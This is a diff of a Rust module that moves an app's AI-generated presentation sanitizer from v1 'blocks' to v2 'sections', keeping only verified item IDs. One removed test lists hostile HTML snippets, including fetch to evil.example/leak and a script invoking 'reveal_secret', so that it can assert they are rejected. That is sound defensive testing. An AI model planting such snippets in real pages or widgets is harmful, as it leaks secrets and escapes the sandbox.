+            "items": obj.get("clusters"),
+        })),
+        "relation_map" => Some(json!({
+            "kind": "relations",
+            "title": obj.get("heading"),
+            "relations": obj.get("edges"),
+            "item_ids": obj.get("nodes"),
+        })),
+        "metric_strip" => {
+            let bullets: Vec<Value> = obj
+                .get("metrics")
+                .and_then(Value::as_array)
+                .map(|metrics| {
+                    metrics
+                        .iter()
+                        .filter_map(|m| {
+                            let label = m.get("label")?.as_str()?;
+                            let val = m.get("value")?.as_str()?;
+                            Some(Value::String(format!("{label}: {val}")))
+                        })
+                        .collect()
+                })
+                .unwrap_or_default();
+            Some(json!({
+                "kind": "highlights",
+                "title": obj.get("heading"),
+                "bullets": bullets,
+            }))
+        }
+        _ => None,
+    }
+}
+
+fn collect_item_ids_from_section(section: &Value, out: &mut Vec<String>) {
+    let Some(obj) = section.as_object() else {
         return;
     };
-    let push_list = |value: Option<&Value>, out: &mut Vec<String>| {
-        if let Some(arr) = value.and_then(Value::as_array) {
-            for item in arr {
-                if let Some(id) = item.as_str() {
+    if let Some(arr) = obj
+        .get("item_ids")
+        .or_else(|| obj.get("itemIds"))
+        .and_then(Value::as_array)
+    {
+        for raw in arr {
+            if let Some(id) = raw.as_str().or_else(|| {
+                raw.get("itemId")
+                    .or_else(|| raw.get("item_id"))
+                    .and_then(Value::as_str)
+            }) {
+                out.push(id.to_owned());
+            }
+        }
+    }
+    if let Some(items) = obj.get("items").and_then(Value::as_array) {
+        for item in items {
+            if let Some(id) = item
+                .get("item_id")
+                .or_else(|| item.get("itemId"))
+                .and_then(Value::as_str)
+            {
+                out.push(id.to_owned());
+            }
+            if let Some(arr) = item.get("itemIds").and_then(Value::as_array) {
+                for raw in arr {
+                    if let Some(id) = raw.as_str() {
+                        out.push(id.to_owned());
+                    }
+                }
+            }
+        }
+    }
+    if let Some(events) = obj.get("events").and_then(Value::as_array) {
+        for event in events {
+            if let Some(id) = event
+                .get("item_id")
+                .or_else(|| event.get("itemId"))
+                .and_then(Value::as_str)
+            {
+                out.push(id.to_owned());
+            }
+        }
+    }
+    if let Some(rels) = obj.get("relations").and_then(Value::as_array) {
+        for rel in rels {
+            for k in [
+                "from_item_id",
+                "fromItemId",
+                "to_item_id",
+                "toItemId",
+                "from",
+                "to",
+            ] {
+                if let Some(id) = rel.get(k).and_then(Value::as_str) {
                     out.push(id.to_owned());
                 }
             }
         }
-    };
-    push_list(map.get("itemIds").or_else(|| map.get("item_ids")), out);
-    if let Some(items) = map.get("items").and_then(Value::as_array) {
-        for entry in items {
-            if let Some(id) = entry
-                .get("itemId")
-                .or_else(|| entry.get("item_id"))
-                .and_then(Value::as_str)
-            {
-                out.push(id.to_owned());
-            }
-        }
-    }
-    if let Some(media) = map.get("media").and_then(Value::as_array) {
-        for entry in media {
-            if let Some(id) = entry
-                .get("itemId")
-                .or_else(|| entry.get("item_id"))
-                .and_then(Value::as_str)
-            {
-                out.push(id.to_owned());
-            }
-        }
-    }
-    if let Some(rows) = map.get("rows").and_then(Value::as_array) {
-        for row in rows {
-            if let Some(id) = row
-                .get("itemId")
-                .or_else(|| row.get("item_id"))
-                .and_then(Value::as_str)
-            {
-                out.push(id.to_owned());
-            }
-        }
-    }
-    if let Some(events) = map.get("events").and_then(Value::as_array) {
-        for event in events {
-            push_list(event.get("itemIds").or_else(|| event.get("item_ids")), out);
-        }
-    }
-    if let Some(clusters) = map.get("clusters").and_then(Value::as_array) {
-        for cluster in clusters {
-            push_list(
-                cluster.get("itemIds").or_else(|| cluster.get("item_ids")),
-                out,
-            );
-        }
-    }
-    if let Some(nodes) = map.get("nodes").and_then(Value::as_array) {
-        for node in nodes {
-            if let Some(id) = node
-                .get("itemId")
-                .or_else(|| node.get("item_id"))
-                .and_then(Value::as_str)
-            {
-                out.push(id.to_owned());
-            }
-        }
     }
 }
 
-fn sanitize_block(raw: &Value, verified: &HashMap<String, Value>) -> Result<Option<Value>> {
-    let Some(map) = raw.as_object() else {
-        return Ok(None);
-    };
-    let Some(kind) = map.get("type").and_then(Value::as_str) else {
-        return Ok(None);
-    };
-    match kind {
-        "callout" => {
-            let body = required_clipped(map.get("body"), "body", 2_000)?;
-            let tone = match map.get("tone").and_then(Value::as_str) {
-                Some("insight") => "insight",
-                Some("warning") => "warning",
-                _ => "info",
+fn collect_folder_requests(
+    sections: &[Value],
+    verified: &HashMap<String, Value>,
+) -> (Vec<(String, String)>, Vec<String>) {
+    let mut entry_pairs = Vec::new();
+    let mut expand_parents = Vec::new();
+    for section in sections {
+        let Some(items) = section.get("items").and_then(Value::as_array) else {
+            continue;
+        };
+        for item in items {
+            let Some(raw_id) = item
+                .get("item_id")
+                .or_else(|| item.get("itemId"))
+                .and_then(Value::as_str)
+            else {
+                continue;
             };
-            let item_ids = filter_verified_ids(
-                map.get("itemIds").or_else(|| map.get("item_ids")),
-                verified,
-                MAX_ITEMS_PER_BLOCK,
-            );
-            Ok(Some(json!({
-                "type": "callout",
-                "tone": tone,
-                "title": optional_clipped(map.get("title"), 160),
-                "body": body,
-                "itemIds": item_ids,
-            })))
-        }
-        "item_cards" => {
-            let display = match map.get("display").and_then(Value::as_str) {
-                Some("grid") => "grid",
-                Some("gallery") => "gallery",
-                Some("compact") => "compact",
-                _ => "list",
+            let Ok(parsed) = ItemId::parse(raw_id, "item_id") else {
+                continue;
             };
-            let mut items = Vec::new();
-            if let Some(raw_items) = map.get("items").and_then(Value::as_array) {
-                for entry in raw_items.iter().take(MAX_ITEMS_PER_BLOCK) {
-                    let Some(raw_id) = entry
-                        .get("itemId")
-                        .or_else(|| entry.get("item_id"))
-                        .and_then(Value::as_str)
-                    else {
-                        continue;
-                    };
-                    let Ok(parsed) = ItemId::parse(raw_id, "item_id") else {
-                        continue;
-                    };
-                    let canonical = parsed.to_string();
-                    let Some(resolved) = verified.get(&canonical) else {
-                        continue;
-                    };
-                    items.push(json!({
-                        "itemId": canonical,
-                        "reason": optional_clipped(entry.get("reason"), 300),
-                        "highlight": optional_clipped(entry.get("highlight"), 400),
-                        "badge": optional_clipped(entry.get("badge"), 40),
-                        "resolved": resolved,
-                    }));
-                }
+            let canonical_id = parsed.to_string();
+            if !verified.contains_key(&canonical_id) {
+                continue;
             }
-            if items.is_empty() {
-                return Ok(None);
-            }
-            Ok(Some(json!({
-                "type": "item_cards",
-                "heading": optional_clipped(map.get("heading"), 160),
-                "display": display,
-                "items": items,
-            })))
-        }
-        "comparison_table" => {
-            let columns: Vec<String> = map
-                .get("columns")
+            if let Some(eids) = item
+                .get("folder_entry_ids")
+                .or_else(|| item.get("folderEntryIds"))
                 .and_then(Value::as_array)
-                .map(|cols| {
-                    cols.iter()
-                        .filter_map(Value::as_str)
-                        .take(MAX_TABLE_COLUMNS)
-                        .map(|c| clip_str(c, 80))
-                        .collect()
-                })
-                .unwrap_or_default();
-            if columns.is_empty() {
-                return Ok(None);
-            }
-            let mut rows = Vec::new();
-            if let Some(raw_rows) = map.get("rows").and_then(Value::as_array) {
-                for row in raw_rows.iter().take(MAX_TABLE_ROWS) {
-                    let Some(label) = optional_clipped(row.get("label"), 120) else {
-                        continue;
-                    };
-                    let item_id = row
-                        .get("itemId")
-                        .or_else(|| row.get("item_id"))
-                        .and_then(Value::as_str)
-                        .and_then(|raw| ItemId::parse(raw, "item_id").ok())
-                        .map(|id| id.to_string())
-                        .filter(|id| verified.contains_key(id));
-                    let cells: Vec<String> = row
-                        .get("cells")
-                        .and_then(Value::as_array)
-                        .map(|cells| {
-                            cells
-                                .iter()
-                                .take(columns.len())
-                                .map(|cell| match cell {
-                                    Value::String(s) => clip_str(s, 300),
-                                    Value::Number(n) => n.to_string(),
-                                    Value::Bool(b) => b.to_string(),
-                                    _ => String::new(),
-                                })
-                                .collect()
-                        })
-                        .unwrap_or_default();
-                    rows.push(json!({
-                        "label": label,
-                        "itemId": item_id,
-                        "cells": cells,
-                    }));
+            {
+                for eid in eids
+                    .iter()
+                    .filter_map(Value::as_str)
+                    .take(MAX_EXPANDED_FOLDER_ENTRIES)
+                {
+                    entry_pairs.push((canonical_id.clone(), eid.to_owned()));
                 }
             }
-            if rows.is_empty() {
-                return Ok(None);
+            let expand = item
+                .get("expand_children")
+                .or_else(|| item.get("expandChildren"))
+                .and_then(Value::as_bool)
+                .unwrap_or(false);
+            if expand {
+                expand_parents.push(canonical_id);
             }
-            Ok(Some(json!({
-                "type": "comparison_table",
-                "heading": optional_clipped(map.get("heading"), 160),
-                "columns": columns,
-                "rows": rows,
-            })))
         }
-        "timeline" => {
-            let mut events = Vec::new();
-            if let Some(raw_events) = map.get("events").and_then(Value::as_array) {
-                for event in raw_events.iter().take(MAX_ITEMS_PER_BLOCK) {
-                    let Some(title) = optional_clipped(event.get("title"), 160) else {
-                        continue;
-                    };
-                    let date_label = optional_clipped(
-                        event.get("dateLabel").or_else(|| event.get("date_label")),
-                        60,
-                    )
-                    .unwrap_or_default();
-                    let summary = optional_clipped(event.get("summary"), 400).unwrap_or_default();
-                    let item_ids = filter_verified_ids(
-                        event.get("itemIds").or_else(|| event.get("item_ids")),
-                        verified,
-                        8,
-                    );
-                    events.push(json!({
-                        "dateLabel": date_label,
-                        "title": title,
-                        "summary": summary,
-                        "itemIds": item_ids,
-                    }));
-                }
-            }
-            if events.is_empty() {
-                return Ok(None);
-            }
-            Ok(Some(json!({
-                "type": "timeline",
-                "heading": optional_clipped(map.get("heading"), 160),
-                "events": events,
-            })))
-        }
-        "gallery" => {
-            let mut media = Vec::new();
-            if let Some(raw_media) = map.get("media").and_then(Value::as_array) {
-                for entry in raw_media.iter().take(MAX_ITEMS_PER_BLOCK) {
-                    let Some(raw_id) = entry
-                        .get("itemId")
-                        .or_else(|| entry.get("item_id"))
-                        .and_then(Value::as_str)
-                    else {
-                        continue;
-                    };
-                    let Ok(parsed) = ItemId::parse(raw_id, "item_id") else {
-                        continue;
-                    };
-                    let canonical = parsed.to_string();
-                    let Some(resolved) = verified.get(&canonical) else {
-                        continue;
-                    };
-                    media.push(json!({
-                        "itemId": canonical,
-                        "caption": optional_clipped(entry.get("caption"), 200),
-                        "resolved": resolved,
-                    }));
-                }
-            }
-            if media.is_empty() {
-                return Ok(None);
-            }
-            Ok(Some(json!({
-                "type": "gallery",
-                "heading": optional_clipped(map.get("heading"), 160),
-                "media": media,
-            })))
-        }
-        "narrative_cluster" => {
-            let mut clusters = Vec::new();
-            if let Some(raw_clusters) = map.get("clusters").and_then(Value::as_array) {
-                for cluster in raw_clusters.iter().take(12) {
-                    let Some(title) = optional_clipped(cluster.get("title"), 160) else {
-                        continue;
-                    };
-                    let item_ids = filter_verified_ids(
-                        cluster.get("itemIds").or_else(|| cluster.get("item_ids")),
-                        verified,
-                        MAX_ITEMS_PER_BLOCK,
-                    );
-                    clusters.push(json!({
-                        "narrativeId": optional_clipped(
-                            cluster.get("narrativeId").or_else(|| cluster.get("narrative_id")),
-                            64
-                        ),
-                        "title": title,
-                        "purpose": optional_clipped(cluster.get("purpose"), 200),
-                        "summary": optional_clipped(cluster.get("summary"), 500).unwrap_or_default(),
-                        "itemIds": item_ids,
-                    }));
-                }
-            }
-            if clusters.is_empty() {
-                return Ok(None);
-            }
-            Ok(Some(json!({
-                "type": "narrative_cluster",
-                "heading": optional_clipped(map.get("heading"), 160),
-                "clusters": clusters,
-            })))
-        }
-        "relation_map" => {
-            let mut nodes = Vec::new();
-            let mut node_ids = BTreeSet::new();
-            if let Some(raw_nodes) = map.get("nodes").and_then(Value::as_array) {
-                for node in raw_nodes.iter().take(MAX_GRAPH_NODES) {
-                    let Some(id) = optional_clipped(node.get("id"), 64) else {
-                        continue;
-                    };
-                    let Some(label) = optional_clipped(node.get("label"), 80) else {
-                        continue;
-                    };
-                    let item_id = node
-                        .get("itemId")
-                        .or_else(|| node.get("item_id"))
-                        .and_then(Value::as_str)
-                        .and_then(|raw| ItemId::parse(raw, "item_id").ok())
-                        .map(|parsed| parsed.to_string())
-                        .filter(|canonical| verified.contains_key(canonical));
-                    node_ids.insert(id.clone());
-                    nodes.push(json!({
-                        "id": id,
-                        "label": label,
-                        "itemId": item_id,
-                        "group": optional_clipped(node.get("group"), 40),
-                    }));
-                }
-            }
-            if nodes.is_empty() {
-                return Ok(None);
-            }
-            let mut edges = Vec::new();
-            if let Some(raw_edges) = map.get("edges").and_then(Value::as_array) {
-                for edge in raw_edges.iter().take(MAX_GRAPH_EDGES) {
-                    let Some(from) = optional_clipped(edge.get("from"), 64) else {
-                        continue;
-                    };
-                    let Some(to) = optional_clipped(edge.get("to"), 64) else {
-                        continue;
-                    };
-                    if node_ids.contains(&from) && node_ids.contains(&to) {
-                        edges.push(json!({
-                            "from": from,
-                            "to": to,
-                            "label": optional_clipped(edge.get("label"), 60),
-                        }));
+    }
+    (entry_pairs, expand_parents)
+}
+
+fn sanitize_section(
+    raw: &Value,
+    index: usize,
+    verified: &HashMap<String, Value>,
+    folder_entries: &HashMap<String, Value>,
+    expanded_by_parent: &HashMap<String, Vec<String>>,
+) -> Result<Option<Value>> {
+    let Some(obj) = raw.as_object() else {
+        return Ok(None);
+    };
+    let raw_kind = obj
+        .get("kind")
+        .and_then(Value::as_str)
+        .unwrap_or("cards")
+        .trim()
+        .to_ascii_lowercase();
+    let kind = if SECTION_KINDS.contains(&raw_kind.as_str()) {
+        raw_kind
+    } else {
+        "cards".to_owned()
+    };
+
+    let display_hint =
+        normalize_item_display_hint(obj.get("display_hint").or_else(|| obj.get("displayHint")));
+    let title = optional_clipped(obj.get("title"), 160);
+    let body = optional_clipped(obj.get("body"), 1_200);
+
+    let bullets: Vec<Value> = obj
+        .get("bullets")
+        .and_then(Value::as_array)
+        .map(|items| {
+            items
+                .iter()
+                .filter_map(|v| optional_clipped(Some(v), 240))
+                .take(8)
+                .map(Value::String)
+                .collect()
+        })
+        .unwrap_or_default();
+
+    let mut clean_items: Vec<Value> = Vec::new();
+    if let Some(items) = obj.get("items").and_then(Value::as_array) {
+        for item in items.iter().take(MAX_ITEMS_PER_SECTION) {
+            if let Some(item_obj) = item.as_object() {
+                if let Some(raw_id) = item_obj
+                    .get("item_id")
+                    .or_else(|| item_obj.get("itemId"))
+                    .and_then(Value::as_str)
+                {
+                    if let Ok(parsed) = ItemId::parse(raw_id, "item_id") {
+                        let canonical = parsed.to_string();
+                        if !verified.contains_key(&canonical) {
+                            continue;
+                        }
+                        let mut entry_ids: Vec<String> = item_obj
+                            .get("folder_entry_ids")
+                            .or_else(|| item_obj.get("folderEntryIds"))
+                            .and_then(Value::as_array)
+                            .map(|arr| {
+                                arr.iter()
+                                    .filter_map(Value::as_str)
+                                    .filter(|eid| folder_entries.contains_key(*eid))
+                                    .map(ToOwned::to_owned)
+                                    .collect()
+                            })
+                            .unwrap_or_default();
+                        if let Some(expanded) = expanded_by_parent.get(&canonical) {
+                            for eid in expanded {
+                                if !entry_ids.contains(eid)
+                                    && entry_ids.len() < MAX_EXPANDED_FOLDER_ENTRIES
+                                {
+                                    entry_ids.push(eid.clone());
+                                }
+                            }
+                        }
+                        let highlights: Vec<String> = item_obj
+                            .get("highlights")
+                            .and_then(Value::as_array)
+                            .map(|arr| {
+                                arr.iter()
+                                    .filter_map(|v| optional_clipped(Some(v), 240))
+                                    .take(4)
+                                    .collect()
+                            })
+                            .unwrap_or_default();
+                        let cells: Vec<String> = item_obj
+                            .get("cells")
+                            .and_then(Value::as_array)
+                            .map(|arr| {
+                                arr.iter()
+                                    .filter_map(|v| optional_clipped(Some(v), 160))
+                                    .take(8)
+                                    .collect()
+                            })
+                            .unwrap_or_default();
+                        let mut ref_obj = JsonMap::new();
+                        ref_obj.insert("itemId".to_owned(), Value::String(canonical));
+                        if let Some(reason) = optional_clipped(
+                            item_obj.get("reason").or_else(|| item_obj.get("highlight")),
+                            240,
+                        ) {
+                            ref_obj.insert("reason".to_owned(), Value::String(reason));
+                        }
+                        let item_hint = normalize_item_display_hint(
+                            item_obj
+                                .get("display_hint")
+                                .or_else(|| item_obj.get("displayHint")),
+                        );
+                        if item_hint != "auto" {
+                            ref_obj.insert("displayHint".to_owned(), Value::String(item_hint));
+                        }
+                        if !highlights.is_empty() {
+                            ref_obj.insert(
+                                "highlights".to_owned(),
+                                Value::Array(highlights.into_iter().map(Value::String).collect()),
+                            );
+                        }
+                        if !cells.is_empty() {
+                            ref_obj.insert(
+                                "cells".to_owned(),
+                                Value::Array(cells.into_iter().map(Value::String).collect()),
+                            );
+                        }
+                        if !entry_ids.is_empty() {
+                            ref_obj.insert(
+                                "folderEntryIds".to_owned(),
+                                Value::Array(entry_ids.into_iter().map(Value::String).collect()),
+                            );
+                        }
+                        if item_obj
+                            .get("expand_children")
+                            .or_else(|| item_obj.get("expandChildren"))
+                            .and_then(Value::as_bool)
+                            == Some(true)
+                        {
+                            ref_obj.insert("expandChildren".to_owned(), Value::Bool(true));
+                        }
+                        clean_items.push(Value::Object(ref_obj));
                     }
                 }
             }
-            Ok(Some(json!({
-                "type": "relation_map",
-                "heading": optional_clipped(map.get("heading"), 160),
-                "nodes": nodes,
-                "edges": edges,
-            })))
         }
-        "metric_strip" => {
-            let mut metrics = Vec::new();
-            if let Some(raw_metrics) = map.get("metrics").and_then(Value::as_array) {
-                for metric in raw_metrics.iter().take(8) {
-                    let Some(label) = optional_clipped(metric.get("label"), 60) else {
-                        continue;
-                    };
-                    let Some(value) = optional_clipped(metric.get("value"), 60) else {
-                        continue;
-                    };
-                    metrics.push(json!({
-                        "label": label,
-                        "value": value,
-                        "hint": optional_clipped(metric.get("hint"), 120),
-                    }));
-                }
-            }
-            if metrics.is_empty() {
-                return Ok(None);
-            }
-            Ok(Some(json!({
-                "type": "metric_strip",
-                "metrics": metrics,
-            })))
-        }
-        "followup_queries" => {
-            let mut queries = Vec::new();
-            if let Some(raw_queries) = map.get("queries").and_then(Value::as_array) {
-                for entry in raw_queries.iter().take(8) {
-                    let Some(query) = optional_clipped(entry.get("query"), 300) else {
-                        continue;
-                    };
-                    let label = optional_clipped(entry.get("label"), 80)
-                        .unwrap_or_else(|| clip_str(&query, 40));
-                    let intent = match entry.get("intent").and_then(Value::as_str) {
-                        Some("refine") => "refine",
-                        Some("compare") => "compare",
-                        _ => "expand",
-                    };
-                    queries.push(json!({
-                        "label": label,
-                        "query": query,
-                        "intent": intent,
-                    }));
-                }
-            }
-            if queries.is_empty() {
-                return Ok(None);
-            }
-            Ok(Some(json!({
-                "type": "followup_queries",
-                "heading": optional_clipped(map.get("heading"), 120),
-                "queries": queries,
-            })))
-        }
-        "widget_slot" => {
-            // Track A may emit a placeholder slot; executable payloads must go through `ui_render_widget`.
-            let title =
-                optional_clipped(map.get("title"), 160).unwrap_or_else(|| "扩展视图".to_owned());
-            let summary = optional_clipped(map.get("summary"), 400).unwrap_or_default();
-            Ok(Some(json!({
-                "type": "widget_slot",
-                "widgetId": optional_clipped(map.get("widgetId"), 64)
-                    .unwrap_or_else(|| Uuid::now_v7().to_string()),
-                "title": title,
-                "summary": summary,
-                "runtime": "sandbox_html_v1",
-            })))
-        }
-        _ => Ok(None),
     }
+    if let Some(ids) = obj
+        .get("item_ids")
+        .or_else(|| obj.get("itemIds"))
+        .and_then(Value::as_array)
+    {
+        for raw_id in ids.iter().take(MAX_ITEMS_PER_SECTION) {
+            if let Some(id_str) = raw_id.as_str() {
+                if let Ok(parsed) = ItemId::parse(id_str, "item_id") {
+                    let canonical = parsed.to_string();
+                    if verified.contains_key(&canonical)
+                        && !clean_items
+                            .iter()
+                            .any(|it| it.get("itemId").and_then(Value::as_str) == Some(&canonical))
+                    {
+                        clean_items.push(json!({ "itemId": canonical }));
+                    }
+                }
+            }
+        }
+    }
+
+    let compare_fields: Vec<Value> = obj
+        .get("compare_fields")
+        .or_else(|| obj.get("compareFields"))
+        .and_then(Value::as_array)
+        .map(|arr| {
+            arr.iter()
+                .filter_map(|v| optional_clipped(Some(v), 48))
+                .take(8)
+                .map(Value::String)
+                .collect()
+        })
+        .unwrap_or_default();
+
+    let clean_events: Vec<Value> = obj
+        .get("events")
+        .and_then(Value::as_array)
+        .map(|arr| {
+            arr.iter()
+                .filter_map(|ev| {
+                    let date = optional_clipped(ev.get("date"), 48)?;
+                    let label = optional_clipped(ev.get("label"), 160)?;
+                    let mut out_ev = JsonMap::new();
+                    out_ev.insert("date".to_owned(), Value::String(date));
+                    out_ev.insert("label".to_owned(), Value::String(label));
+                    if let Some(note) = optional_clipped(ev.get("note"), 240) {
+                        out_ev.insert("note".to_owned(), Value::String(note));
+                    }
+                    if let Some(raw_id) = ev
+                        .get("item_id")
+                        .or_else(|| ev.get("itemId"))
+                        .and_then(Value::as_str)
+                    {
+                        if let Ok(parsed) = ItemId::parse(raw_id, "item_id") {
+                            let canonical = parsed.to_string();
+                            if verified.contains_key(&canonical) {
+                                out_ev.insert("itemId".to_owned(), Value::String(canonical));
+                            }
+                        }
+                    }
+                    Some(Value::Object(out_ev))
+                })
+                .take(MAX_ITEMS_PER_SECTION)
+                .collect()
+        })
+        .unwrap_or_default();
+
+    let clean_relations: Vec<Value> = obj
+        .get("relations")
+        .and_then(Value::as_array)
+        .map(|arr| {
+            arr.iter()
+                .filter_map(|rel| {
+                    let from_raw = rel
+                        .get("from_item_id")
+                        .or_else(|| rel.get("fromItemId"))
+                        .or_else(|| rel.get("from"))
+                        .and_then(Value::as_str)?;
+                    let to_raw = rel
+                        .get("to_item_id")
+                        .or_else(|| rel.get("toItemId"))
+                        .or_else(|| rel.get("to"))
+                        .and_then(Value::as_str)?;
+                    let from_id = ItemId::parse(from_raw, "from_item_id").ok()?.to_string();
+                    let to_id = ItemId::parse(to_raw, "to_item_id").ok()?.to_string();
+                    if !verified.contains_key(&from_id) || !verified.contains_key(&to_id) {
+                        return None;
+                    }
+                    let mut out_rel = JsonMap::new();
+                    out_rel.insert("fromItemId".to_owned(), Value::String(from_id));
+                    out_rel.insert("toItemId".to_owned(), Value::String(to_id));
+                    if let Some(rk) = optional_clipped(rel.get("kind"), 64) {
+                        out_rel.insert("kind".to_owned(), Value::String(rk));
+                    }
+                    if let Some(note) = optional_clipped(rel.get("note"), 200) {
+                        out_rel.insert("note".to_owned(), Value::String(note));
+                    }
+                    Some(Value::Object(out_rel))
+                })
+                .take(MAX_ITEMS_PER_SECTION)
+                .collect()
+        })
+        .unwrap_or_default();
+
+    if body.is_none()
+        && bullets.is_empty()
+        && clean_items.is_empty()
+        && clean_events.is_empty()
+        && clean_relations.is_empty()
+    {
+        return Ok(None);
+    }
+
+    let mut out = JsonMap::new();
+    out.insert(
+        "id".to_owned(),
+        Value::String(
+            optional_clipped(obj.get("id"), 64).unwrap_or_else(|| format!("sec-{}", index + 1)),
+        ),
+    );
+    out.insert("kind".to_owned(), Value::String(kind));
+    if let Some(title) = title {
+        out.insert("title".to_owned(), Value::String(title));
+    }
+    if display_hint != "auto" {
+        out.insert("displayHint".to_owned(), Value::String(display_hint));
+    }
+    if let Some(body) = body {
+        out.insert("body".to_owned(), Value::String(body));
+    }
+    if !bullets.is_empty() {
+        out.insert("bullets".to_owned(), Value::Array(bullets));
+    }
+    if !clean_items.is_empty() {
+        out.insert("items".to_owned(), Value::Array(clean_items));
+    }
+    if !compare_fields.is_empty() {
+        out.insert("compareFields".to_owned(), Value::Array(compare_fields));
+    }
+    if !clean_events.is_empty() {
+        out.insert("events".to_owned(), Value::Array(clean_events));
+    }
+    if !clean_relations.is_empty() {
+        out.insert("relations".to_owned(), Value::Array(clean_relations));
+    }
+    Ok(Some(Value::Object(out)))
 }
 
-fn filter_verified_ids(
-    value: Option<&Value>,
-    verified: &HashMap<String, Value>,
-    limit: usize,
-) -> Vec<String> {
-    let mut ids = Vec::new();
-    let Some(arr) = value.and_then(Value::as_array) else {
-        return ids;
-    };
-    for raw in arr {
-        if ids.len() >= limit {
-            break;
-        }
-        if let Some(text) = raw.as_str() {
-            if let Ok(parsed) = ItemId::parse(text, "item_id") {
-                let canonical = parsed.to_string();
-                if verified.contains_key(&canonical) && !ids.contains(&canonical) {
-                    ids.push(canonical);
-                }
-            }
-        }
+fn sanitize_followups(raw: &[Value]) -> Vec<Value> {
+    let mut followups = Vec::new();
+    for item in raw.iter().take(MAX_FOLLOWUPS) {
+        let Some(label) = optional_clipped(item.get("label"), 64) else {
+            continue;
+        };
+        let Some(query) = optional_clipped(item.get("query"), 300) else {
+            continue;
+        };
+        let intent = match item.get("intent").and_then(Value::as_str) {
+            Some("expand") => "expand",
+            Some("compare") => "compare",
+            _ => "refine",
+        };
+        followups.push(json!({
+            "label": label,
+            "query": query,
+            "intent": intent,
+        }));
     }
-    ids
+    followups
 }
 
 fn clip_str(text: &str, max_chars: usize) -> String {
@@ -917,11 +1181,6 @@ fn optional_clipped(value: Option<&Value>, max_chars: usize) -> Option<String> {
         .and_then(Value::as_str)
         .map(|s| clip_str(s, max_chars))
         .filter(|s| !s.is_empty())
-}
-
-fn required_clipped(value: Option<&Value>, field: &str, max_chars: usize) -> Result<String> {
-    optional_clipped(value, max_chars)
-        .ok_or_else(|| IwError::validation(field, format!("{field} must not be empty")))
 }
 
 #[cfg(test)]
@@ -964,77 +1223,67 @@ mod tests {
     }
 
     #[test]
-    fn declarative_presentation_drops_hallucinated_ids_and_hydrates_verified_items() {
+    fn semantic_presentation_v2_hydrates_verified_items_and_skips_hallucinations() {
         let dir = TempDataDir::new();
         let db = Db::open(dir.path().join("infoworld.db")).expect("open db");
         let real_id = seed_item(&db, "架构评审纪要", Some(ItemFormat::Markdown));
 
         let mut args = JsonMap::new();
-        args.insert("layout".to_owned(), json!("grid"));
+        args.insert("layout_hint".to_owned(), json!("cards"));
         args.insert(
-            "blocks".to_owned(),
+            "summary".to_owned(),
+            json!("本次架构评审共整理 1 份核心文档。"),
+        );
+        args.insert(
+            "sections".to_owned(),
             json!([
                 {
-                    "type": "item_cards",
-                    "display": "grid",
+                    "kind": "cards",
+                    "display_hint": "card",
                     "items": [
-                        { "itemId": real_id.to_string(), "reason": "直接相关", "badge": "核心" },
-                        { "itemId": "00000000-0000-4000-8000-000000000099", "reason": "幻觉" }
+                        { "item_id": real_id.to_string(), "reason": "直接相关", "highlights": ["关键决定：使用 SQLite"] },
+                        { "item_id": "00000000-0000-4000-8000-000000000099", "reason": "幻觉" }
                     ]
-                },
-                {
-                    "type": "followup_queries",
-                    "queries": [{ "label": "按时间线查看", "query": "架构评审时间线" }]
                 }
             ]),
         );
+        args.insert(
+            "followups".to_owned(),
+            json!([{ "label": "按时间线查看", "query": "架构评审时间线" }]),
+        );
 
         let validated = validate_declarative_presentation(&db, &args).expect("validate");
-        assert_eq!(validated["schemaVersion"], 1);
-        assert_eq!(validated["layout"], "grid");
-        let cards = validated["blocks"][0]["items"].as_array().expect("cards");
+        assert_eq!(validated["schemaVersion"], 2);
+        assert_eq!(validated["layoutHint"], "cards");
+        let cards = validated["sections"][0]["items"].as_array().expect("cards");
         assert_eq!(cards.len(), 1);
         assert_eq!(cards[0]["itemId"], real_id.to_string());
-        assert_eq!(cards[0]["resolved"]["title"], "架构评审纪要");
-        assert_eq!(cards[0]["resolved"]["format"], "markdown");
-        assert_eq!(cards[0]["resolved"]["hasSecret"], false);
+        let resolved = &validated["itemsById"][real_id.to_string()];
+        assert_eq!(resolved["title"], "架构评审纪要");
+        assert_eq!(resolved["format"], "markdown");
+        assert_eq!(resolved["hasSecret"], false);
+        assert_eq!(validated["followups"][0]["label"], "按时间线查看");
     }
 
     #[test]
-    fn sandboxed_widget_rejects_host_escape_and_network_calls_and_scopes_items() {
-        for hostile in [
-            "<script>window.__TAURI_INTERNALS__.invoke('reveal_secret')</script>",
-            "<script>fetch('https://evil.example/leak')</script>",
-            "<base href='https://evil.example'>",
-            "<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example\">",
-            "<a href=\"javascript:alert(1)\">x</a>",
-            "<iframe src=\"https://evil.example\"></iframe>",
-            "<script src=\"https://cdn.example/evil.js\"></script>",
-        ] {
-            assert!(
-                check_widget_static_safety(hostile, "", "").is_err(),
-                "must reject hostile widget snippet: {hostile}"
-            );
-        }
-
+    fn legacy_v1_blocks_convert_to_v2_and_drop_widget_slot() {
         let dir = TempDataDir::new();
         let db = Db::open(dir.path().join("infoworld.db")).expect("open db");
         let real_id = seed_item(&db, "预算数据表", Some(ItemFormat::Excel));
         let mut args = JsonMap::new();
-        args.insert("title".to_owned(), json!("预算对比图"));
-        args.insert("summary".to_owned(), json!("离线 SVG 柱状图"));
-        args.insert("html".to_owned(), json!("<div id=\"app\">chart</div>"));
-        args.insert("height".to_owned(), json!(1500));
         args.insert(
-            "item_ids".to_owned(),
-            json!([real_id.to_string(), "00000000-0000-4000-8000-000000000099"]),
+            "blocks".to_owned(),
+            json!([
+                { "type": "widget_slot", "title": "旧沙箱" },
+                { "type": "item_cards", "display": "list", "items": [{ "itemId": real_id.to_string() }] },
+                { "type": "followup_queries", "queries": [{ "label": "继续", "query": "预算明细" }] }
+            ]),
         );
 
-        let result = validate_sandboxed_widget(&db, &args).expect("safe widget");
-        let payload = &result["blocks"][0]["payload"];
-        assert_eq!(payload["height"], MAX_WIDGET_HEIGHT);
-        let allowed = payload["allowedItemIds"].as_array().expect("allowed ids");
-        assert_eq!(allowed.len(), 1);
-        assert_eq!(allowed[0], real_id.to_string());
+        let result = validate_declarative_presentation(&db, &args).expect("convert v1");
+        assert_eq!(result["schemaVersion"], 2);
+        assert_eq!(result["sections"].as_array().expect("sections").len(), 1);
+        assert_eq!(result["sections"][0]["kind"], "text_list");
+        assert_eq!(result["followups"][0]["label"], "继续");
     }
 }
